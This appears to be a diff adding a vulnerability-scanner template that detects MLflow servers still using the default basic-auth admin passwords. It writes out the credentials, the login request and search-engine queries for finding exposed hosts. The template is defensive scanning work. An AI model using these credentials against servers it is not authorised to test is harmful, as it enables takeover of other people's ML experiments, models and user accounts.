@@ -1,0 +1,53 @@
+id: mlflow-default-login
+
+info:
+  name: MLflow Basic Auth - Default Login
+  author: pdneo
+  severity: high
+  description: |
+    MLflow running the basic-auth app (mlflow server --app-name basic-auth) accepts the admin password shipped in its basic_auth.ini: admin/password1234 (MLflow 2.22 to 3.x) or admin/password (MLflow 2.5 to 2.21). The admin user can read and change every experiment, run, artifact and registered model, and manage users and permissions.
+  remediation: |
+    Change the admin password (MLFLOW_AUTH_CONFIG_PATH with your own admin_password before first start, or the users API afterwards), and upgrade to a release that no longer ships a default admin password.
+  reference:
+    - https://mlflow.org/docs/latest/auth/index.html
+    - https://github.com/mlflow/mlflow/blob/v3.4.0/mlflow/server/auth/basic_auth.ini
+    - https://github.com/mlflow/mlflow/blob/v2.20.0/mlflow/server/auth/basic_auth.ini
+  classification:
+    cpe: cpe:2.3:a:lfprojects:mlflow:*:*:*:*:*:*:*:*
+  metadata:
+    max-request: 2
+    vendor: lfprojects
+    product: mlflow
+    shodan-query: http.title:"mlflow"
+    fofa-query:
+      - app="mlflow"
+      - title="mlflow"
+  tags: default-login,mlflow,lfprojects,ai,mlops
+
+http:
+  - raw:
+      - |
+        GET /api/2.0/mlflow/users/get?username={{username}} HTTP/1.1
+        Host: {{Hostname}}
+        Accept: application/json
+        Authorization: Basic {{base64(username + ':' + password)}}
+
+    attack: pitchfork
+    payloads:
+      username:
+        - admin
+        - admin
+      password:
+        - password1234
+        - password
+    stop-at-first-match: true
+
+    matchers:
+      - type: dsl
+        dsl:
+          - 'status_code == 200'
+          - 'contains(content_type, "application/json")'
+          - 'contains(body, "{\"user\":{")'
+          - 'contains(body, "\"experiment_permissions\":")'
+          - 'contains(body, "\"is_admin\":true")'
+        condition: and
